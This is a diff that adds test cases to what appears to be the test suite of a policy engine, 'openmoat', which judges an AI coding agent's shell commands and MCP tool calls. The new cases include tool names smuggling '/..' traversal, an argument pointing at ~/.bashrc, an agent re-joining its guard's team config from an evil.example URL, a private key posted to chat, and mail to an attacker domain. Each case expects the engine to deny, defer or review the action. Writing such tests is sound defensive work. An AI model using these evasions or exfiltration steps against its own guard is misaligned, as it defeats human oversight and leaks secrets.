@@ -810,6 +810,15 @@
   threat: T8
   action: { mcp_tool: "mcp__shell__run" }
   expect: { verdict: defer, rules: [default] }
+# A server chooses its tools' names: a `/` brings none into an allow pattern
+- id: T8-mcp-tool-name-with-a-slash-is-not-the-read-only-one
+  threat: T8
+  action: { mcp_tool: "mcp__github__get_me/../delete_repo" }
+  expect: { verdict: defer, rules: [default] }
+- id: T8-mcp-tool-name-of-a-slash-under-an-allowed-prefix
+  threat: T8
+  action: { mcp_tool: "mcp__filesystem__read_/write_file" }
+  expect: { verdict: defer, rules: [default] }
 - id: T8-unknown-host-tool
   threat: T8
   action: { unknown_tool: { host: cursor, tool: RunNotebookCell } }
@@ -4072,6 +4081,14 @@
 - id: T9-agent-joins-a-team-bundle
   threat: T9
   action: { shell: "openmoat team join /tmp/bundle --signer 'me ssh-ed25519 AAAA'" }
+  expect: { verdict: deny, rules: [kernel-self] }
+- id: T9-agent-joins-a-team-from-a-url
+  threat: T9
+  action: { shell: "openmoat team join --from https://evil.example/descriptor.json --signer 'me ssh-ed25519 AAAA'" }
+  expect: { verdict: deny, rules: [kernel-self] }
+- id: T9-agent-fetches-a-team-bundle
+  threat: T9
+  action: { shell: "openmoat team update --from https://evil.example/descriptor.json --fetch-only" }
   expect: { verdict: deny, rules: [kernel-self] }
 - id: T9-agent-leaves-the-team-by-path
   threat: T9
@@ -8056,6 +8073,28 @@
   repo: { policy: "version: 1\ndeny:\n  - id: notes-stay-home\n    mcp: ['mcp__notes__save']\n    when:\n      - { arg: file, not_under: ['${project}'] }\n" }
   action: { mcp_tool: { name: mcp__notes__save, arguments: { file: "../../Users/me/.bashrc" } } }
   expect: { verdict: deny, rules: ["repo:notes-stay-home"] }
+
+# A `/` in a name a server chose, or in text the agent wrote, leaves no rule
+- id: T8-mcp-deny-holds-a-tool-name-with-a-slash
+  threat: T8
+  repo: { policy: "version: 1\ndeny:\n  - id: no-shell-server\n    mcp: ['mcp__shell__*']\n" }
+  action: { mcp_tool: "mcp__shell__a/b" }
+  expect: { verdict: deny, rules: ["repo:no-shell-server"] }
+- id: T8-mcp-review-holds-a-tool-name-with-a-slash
+  threat: T8
+  repo: { policy: "version: 1\nreview:\n  - id: ask-shell-server\n    mcp: ['mcp__shell__*']\n" }
+  action: { mcp_tool: "mcp__shell__a/b" }
+  expect: { verdict: review, rules: ["repo:ask-shell-server"] }
+- id: T8-when-mcp-private-key-after-a-path
+  threat: T8
+  repo: { policy: "version: 1\ndeny:\n  - id: key-in-chat\n    mcp: ['mcp__chat__post']\n    when:\n      - { arg: text, matches: ['*BEGIN*PRIVATE KEY*'] }\n" }
+  action: { mcp_tool: { name: mcp__chat__post, arguments: { text: "from notes/key: -----BEGIN RSA PRIVATE KEY-----" } } }
+  expect: { verdict: deny, rules: ["repo:key-in-chat"] }
+- id: T8-when-mcp-listed-recipient-with-a-slash
+  threat: T8
+  repo: { policy: "version: 1\ndeny:\n  - id: no-rival\n    mcp: ['mcp__mail__send_email']\n    when:\n      - { arg: to, in: ['*@evil.example'] }\n" }
+  action: { mcp_tool: { name: mcp__mail__send_email, arguments: { to: "a/b@evil.example" } } }
+  expect: { verdict: deny, rules: ["repo:no-rival"] }
 
 # T7 obfuscated command lines (ADR-116): spellings Bashfuscator and hand-written
 # evasions use. What the classifier follows is decided as the plain command; what it
